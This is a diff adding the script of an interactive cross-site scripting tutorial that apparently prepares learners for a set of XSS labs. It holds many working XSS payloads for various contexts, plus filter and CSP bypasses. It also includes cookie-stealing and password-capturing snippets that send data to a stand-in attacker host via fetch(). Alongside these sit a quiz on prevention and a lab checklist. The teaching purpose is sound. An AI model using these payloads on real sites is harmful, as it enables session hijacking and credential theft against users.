+    code:'<span class="tag">&lt;a href="</span><span class="in">javascript:alert(document.domain)</span><span class="tag">"&gt;</span>Visit Ashwin’s profile<span class="tag">&lt;/a&gt;</span>',
+    tip:"No < > brackets or quotes needed—javascript: runs code the moment someone clicks the link."
+  },
+  js:{
+    desc:"<b>Inside a &lt;script&gt; block:</b> Your text sits inside single quotes <code>'...'</code>. Type <code>'</code> to end the text early, then write code!",
+    code:'<span class="tag">&lt;script&gt;</span>\n  <span class="kw">var</span> searchTerm = \'<span class="in">\';alert(1)//</span>\';\n<span class="tag">&lt;/script&gt;</span>',
+    tip:"// comments out the leftover '; at the end so JavaScript doesn't crash with a syntax error."
+  },
+  esc:{
+    desc:"<b>When the site adds a backslash (<code>\\'</code>):</b> Send your own backslash first (<code>\\'</code>) to cancel theirs out—or use <code>${alert(1)}</code> inside backticks <code>`...`</code>.",
+    code:'<span class="cm">// Trick A: \\\' becomes \\\\\' -> leaves \' free!</span>\n<span class="kw">var</span> term = \'<span class="in">\\\';alert(1)//</span>\';\n\n<span class="cm">// Trick B: Backticks need no quotes at all</span>\n<span class="kw">var</span> msg = `Hello, <span class="in">${alert(1)}</span>`;',
+    tip:"In Trick A, the first \\ escapes the second \\, freeing your single quote ' to break out."
+  }
+};
+function showCtx(k){
+  const c=CTXS[k];
+  $('#ctx-view').innerHTML=
+    '<p style="margin-bottom:10px">'+c.desc+'</p>'+
+    '<div class="q" style="margin-top:0"><small>Page HTML code (green = what you typed)</small>'+c.code+'</div>'+
+    '<div class="res nt" style="margin-bottom:0"><b>Why this works:</b> '+esc(c.tip)+'</div>';
+}
+$$('#ctx-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#ctx-tabs button').forEach(x=>x.className='alt');
+  b.className='on';
+  showCtx(b.dataset.ctx);
+});
+showCtx('html');
+
+/* Step 5: DOM XSS Sinks Explorer */
+const DOMS={
+  inner:{
+    code:'<span class="cm">// 1. Source: reads ?search=... from URL</span>\n<span class="kw">var</span> q = (<span class="kw">new</span> URLSearchParams(location.search)).get(\'search\');\n\n<span class="cm">// 2. Sink: pastes it straight into page HTML</span>\ndocument.getElementById(\'msg\').innerHTML = q;',
+    payload:'?search=<img src=x onerror=alert(1)>',
+    note:"Browsers ignore <script> tags added via innerHTML—always use <img src=x onerror=alert(1)> or <svg onload=alert(1)>."
+  },
+  docwrite:{
+    code:'<span class="kw">var</span> q = (<span class="kw">new</span> URLSearchParams(location.search)).get(\'search\');\ndocument.write(\'&lt;img src="/track.gif?\' + q + \'"&gt;\');',
+    payload:'?search="><svg onload=alert(1)>',
+    note:"document.write() writes raw HTML while the page loads. Typing \"> closes the <img> tag early so you can add your own tag."
+  },
+  jquery:{
+    code:'<span class="cm">// Sink A: jQuery $() reading #hash from URL</span>\n$(window).on(\'hashchange\', () => $(location.hash));\n\n<span class="cm">// Sink B: jQuery setting a link href from ?returnUrl=</span>\n$(\'#back\').attr(\'href\', (<span class="kw">new</span> URLSearchParams(location.search)).get(\'returnUrl\'));',
+    payload:'#<img src=x onerror=print()>   OR   ?returnUrl=javascript:alert(1)',
+    note:"In older jQuery versions, passing anything starting with '<' into $() creates live HTML tags."
+  }
+};
+function showDom(k){
+  const d=DOMS[k];
+  $('#dom-view').innerHTML=
+    '<div class="q" style="margin-top:0"><small>Vulnerable JavaScript running in the browser</small>'+d.code+'</div>'+
+    '<div class="q safe"><small>Payload to add to the URL</small><span class="in">'+esc(d.payload)+'</span></div>'+
+    '<div class="res nt" style="margin-bottom:0"><b>Tip:</b> '+esc(d.note)+'</div>';
+}
+$$('#dom-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#dom-tabs button').forEach(x=>x.className='alt');
+  b.className='on';
+  showDom(b.dataset.dom);
+});
+showDom('inner');
+
+/* Step 6: Jump back to Step 3 with fix enabled */
+$('#jump-fix').onclick=()=>{
+  $('#sec').checked=true;
+  if($('#xi').value==='ashwin')$('#xi').value="<script>alert('XSS by Ashwin')<\/script>";
+  runXSS();
+  const d=$('#demo');
+  d.scrollIntoView({behavior:'smooth',block:'center'});
+  d.classList.add('flash');
+  setTimeout(()=>d.classList.remove('flash'),1200);
+};
+
+/* Step 7: Lab Techniques */
+const TECHS={
+  canary:{
+    desc:"Type a unique word plus the 4 special symbols—<code>ashwin99\"'&gt;&lt;</code>—then search for <code>ashwin99</code> in the page source to see <b>where</b> it landed and <b>which symbols survived</b>:",
+    leftTitle:"1. What you type in the search box",
+    leftCode:'GET /?search=<span class="in">ashwin99"\'&gt;&lt;</span> HTTP/1.1',
+    rightTitle:"2. What comes back in the HTML",
+    rightCode:'&lt;input value="ashwin99<span class="in">"</span>&amp;#39;&amp;gt;&amp;lt;"&gt;\n<small style="margin-top:8px">&lt; and &gt; were locked, but " survived raw → use " to break out!</small>'
+  },
+  bypass:{
+    desc:"If a site blocks <code>&lt;script&gt;</code> or <code>&lt;img&gt;</code>, use other tags that still run JavaScript—including custom made-up tags like <code>&lt;xss&gt;</code>:",
+    leftTitle:"Custom tag + #x auto-focus trick",
+    leftCode:'&lt;xss id=x tabindex=1 onfocus=alert(1)&gt;&lt;/xss&gt;#x',
+    rightTitle:"Other tags that run JS",
+    rightCode:'&lt;svg onload=alert(1)&gt;\n&lt;body onresize=print()&gt;'
+  },
+  exploit:{
+    desc:"In Labs 23–25, instead of <code>alert(1)</code>, post a Stored XSS comment that steals Ajith’s cookie or captures his autofilled password:",
+    leftTitle:"Stealing Session Cookies (Lab 23)",
+    leftCode:'&lt;script&gt;\n  fetch(\'https://attacker.site/?c=\' + document.cookie);\n&lt;/script&gt;',
+    rightTitle:"Capturing Saved Passwords (Lab 24)",
+    rightCode:'&lt;input name=username id=u&gt;\n&lt;input type=password onchange="fetch(\'https://attacker.site/?p=\'+u.value+\':\'+this.value)"&gt;'
+  },
+  csp:{
+    desc:"<b>CSP (Content Security Policy)</b> is a rulebook header telling the browser which script sources are trusted. Weak rules (like open JSONP endpoints) can still be abused:",
+    leftTitle:"Website’s CSP rulebook header",
+    leftCode:'Content-Security-Policy: script-src \'self\' https://trusted.cdn',
+    rightTitle:"Using the trusted CDN to run alert()",
+    rightCode:'&lt;script src="https://trusted.cdn/jsonp?callback=alert"&gt;&lt;/script&gt;'
+  }
+};
+function showTech(k){
+  const t=TECHS[k];
+  $('#tech-view').innerHTML=
+    '<p style="margin-bottom:10px">'+t.desc+'</p>'+
+    '<div class="split even" style="margin-top:0">'+
+      '<div class="q" style="margin-top:0"><small>'+t.leftTitle+'</small>'+t.leftCode+'</div>'+
+      '<div class="q safe" style="margin-top:0"><small>'+t.rightTitle+'</small>'+t.rightCode+'</div>'+
+    '</div>';
+}
+$$('#tech-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#tech-tabs button').forEach(x=>x.className='alt');
+  b.className='on';
+  showTech(b.dataset.tech);
+});
+showTech('canary');
+
+/* Step 8: Quiz */
+const Q=[
+  ['What are HTML tags (like <b> or <script>)?',['Secret passwords on the server','Instructions inside < > brackets that tell the browser how to draw or run code','Antivirus popups'],1],
+  ['Why does XSS let an attacker read a victim’s session cookie?',['The injected script runs inside the victim’s own browser tab, so the browser trusts it','Cookies are public on Google','It cannot read cookies'],0],
+  ['What is the difference between Reflected XSS and Stored XSS?',['Reflected bounces back from a link; Stored is saved in the database for every visitor','Reflected only works on phones; Stored only works on PCs','No difference'],0],
+  ['Why does <script>alert(1)<\/script> fail inside innerHTML?',['Browsers ignore <script> tags inserted via innerHTML—use <img src=x onerror=alert(1)> instead','innerHTML locks all < and > brackets','alert() is blocked'],0],
+  ['How do developers prevent XSS?',['By hiding search bars','By encoding < > " \' into safe symbols (&lt; &gt;) and using textContent in JS','By making passwords longer'],1]
+];
+function buildQuiz(){
+  $('#quiz').innerHTML=Q.map((q,i)=>
+    '<div class="q-block"><p class="q-title">'+(i+1)+'. '+esc(q[0])+'</p><div class="row" data-a="'+q[2]+'">'+
+    q[1].map(o=>'<button type="button" class="alt">'+esc(o)+'</button>').join('')+'</div></div>'
+  ).join('');
+  let qa=0,qc=0;
+  const box=$('#qs').parentElement;
+  box.className='res nt quiz-foot';
+  $('#qs').textContent='0 of '+Q.length+' answered';
+  $('#qreset').style.display='none';
+  $$('#quiz .row').forEach(r=>r.querySelectorAll('button').forEach(b=>b.onclick=()=>{
+    const a=+r.dataset.a,bs=[...r.querySelectorAll('button')];
+    qa++;if(bs[a]===b)qc++;
+    bs.forEach((x,j)=>{x.disabled=true;x.className=j===a?'on':x===b?'no':'alt'});
+    if(qa<Q.length){
+      $('#qs').textContent=qa+' of '+Q.length+' answered';
+    }else{
+      box.className='res '+(qc===Q.length?'ok':'nt')+' quiz-foot';
+      $('#qs').textContent='Score: '+qc+' of '+Q.length+(qc===Q.length?'. You’re ready for the XSS labs!':'. Skim the steps once more, then jump into the labs.');
+      $('#qreset').style.display='inline-flex';
+    }
+  }));
+}
+$('#qreset').onclick=buildQuiz;
+buildQuiz();
+
+/* Step 8: 30 XSS Labs Checklist */
+const L=[
+  ['Start here: Reflected & Stored basics',[
+    'Reflected XSS into HTML context with nothing encoded',
+    'Stored XSS into HTML context with nothing encoded'
+  ]],
+  ['DOM-based XSS',[
+    'DOM XSS in document.write sink using source location.search',
+    'DOM XSS in innerHTML sink using source location.search',
+    'DOM XSS in jQuery anchor href attribute sink using location.search source',
+    'DOM XSS in jQuery selector sink using a hashchange event',
+    'Reflected DOM XSS',
+    'Stored DOM XSS',
+    'DOM XSS in document.write sink using source location.search inside a select element',
+    'DOM XSS in AngularJS expression with angle brackets and double quotes HTML-encoded'
+  ]],
+  ['XSS Contexts & Filter Bypasses',[
+    'Reflected XSS into attribute with angle brackets HTML-encoded',
+    'Stored XSS into anchor href attribute with double quotes HTML-encoded',
+    'Reflected XSS into a JavaScript string with angle brackets HTML-encoded',
+    'Reflected XSS into HTML context with most tags and attributes blocked',
+    'Reflected XSS into HTML context with all tags blocked except custom ones',
+    'Reflected XSS with event handlers and href attributes blocked',
+    'Reflected XSS with some SVG markup allowed',
+    'Reflected XSS in canonical link tag',
+    'Reflected XSS into a JavaScript string with single quote and backslash escaped',
+    'Reflected XSS into a JavaScript string with angle brackets and double quotes HTML-encoded and single quotes escaped',
+    'Stored XSS into onclick event with angle brackets and double quotes HTML-encoded and single quotes and backslash escaped',
+    'Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped'
+  ]],
+  ['Exploiting XSS & CSP Bypasses',[
+    'Exploiting cross-site scripting to steal cookies',
+    'Exploiting cross-site scripting to capture passwords',
+    'Exploiting XSS to bypass CSRF defenses',
+    'Reflected XSS in a JavaScript URL with some characters blocked',
+    'Reflected XSS protected by very strict CSP, with dangling markup attack',
+    'Reflected XSS protected by CSP, with CSP bypass',
+    'Reflected XSS with AngularJS sandbox escape without strings',
+    'Reflected XSS with AngularJS sandbox escape and CSP'
+  ]]
+];
+let sv={};try{sv=JSON.parse(localStorage.getItem('xss-labs')||'{}')}catch(e){}
+let k=0;
+$('#labs').innerHTML=L.map((g,i)=>
+  '<details class="lab-group"'+(i<1?' open':'')+'><summary><span class="g-left"><span class="chev">&#9656;</span>'+g[0]+'</span><span class="gc">0/'+g[1].length+'</span></summary>'+
+  g[1].map(t=>{const id='x'+k++;return'<label class="lab"><input type="checkbox" id="'+id+'"'+(sv[id]?' checked':'')+'><span>'+esc(t)+'</span></label>'}).join('')+
+  '</details>'
+).join('');
+function pr(){
+  const a=$$('#labs input'),d=a.filter(x=>x.checked).length,pct=(d/a.length*100)+'%';
+  $('#pb').style.width=pct;
+  $('#pt').textContent=d+' of '+a.length+' done';
+  $('#side-pb').style.width=pct;
+  $('#side-pt').textContent=d+' / '+a.length;
+  $$('#labs details').forEach(g=>{
+    const ins=[...g.querySelectorAll('input')];
+    g.querySelector('.gc').textContent=ins.filter(x=>x.checked).length+'/'+ins.length;
+  });
+  a.forEach(x=>sv[x.id]=x.checked);
+  try{localStorage.setItem('xss-labs',JSON.stringify(sv))}catch(e){}
+}
+$$('#labs input').forEach(x=>x.onchange=pr);
+$('#rs').onclick=()=>{$$('#labs input').forEach(x=>x.checked=false);pr()};
+pr();
+
+/* Scroll spy, section reveal & rAF-throttled reading progress */
+const mobNav=$('.mob-nav'),allNavLinks=$$('.mob-nav a, .side-links a');
+const io=new IntersectionObserver(es=>es.forEach(e=>{
+  if(e.isIntersecting){
+    e.target.classList.add('in-view');
+    const target='#'+e.target.id;
+    allNavLinks.forEach(a=>{
+      const on=a.getAttribute('href')===target;
+      a.classList.toggle('active',on);
+      on?a.setAttribute('aria-current','true'):a.removeAttribute('aria-current');
+      if(on&&a.parentElement===mobNav){
+        const left=a.offsetLeft-(mobNav.clientWidth-a.clientWidth)/2;
+        mobNav.scrollTo({left:Math.max(0,left),behavior:'smooth'});
+      }
+    });
+  }
+}),{rootMargin:'-22% 0px -55% 0px'});
+$$('main section').forEach(x=>io.observe(x));
+
+const rp=$('#rp');
+let ticking=false;
+addEventListener('scroll',()=>{
+  if(!ticking){
+    requestAnimationFrame(()=>{
+      rp.style.transform='scaleX('+Math.min(1,scrollY/Math.max(1,document.documentElement.scrollHeight-innerHeight))+')';
+      ticking=false;
+    });
+    ticking=true;
+  }
+},{passive:true});
+
+/* Hero typing animation */
+const ht=$('#ht'),W=["ashwin","<img src=x onerror=alert(1)>","<script>alert(1)<\/script>"];
+if(matchMedia('(prefers-reduced-motion:reduce)').matches){
+  ht.textContent=W[2];
+}else{
+  let w=0,c=0,d=1;
+  (function t(){
+    const x=W[w];c+=d;ht.textContent=x.slice(0,c);
+    let ms=d>0?85:35;
+    if(c===x.length&&d>0){d=-1;ms=1600}
+    else if(c===0&&d<0){d=1;w=(w+1)%W.length;ms=400}
+    setTimeout(t,ms);
+  })();
+}
+</script>
+</body>
+</html>
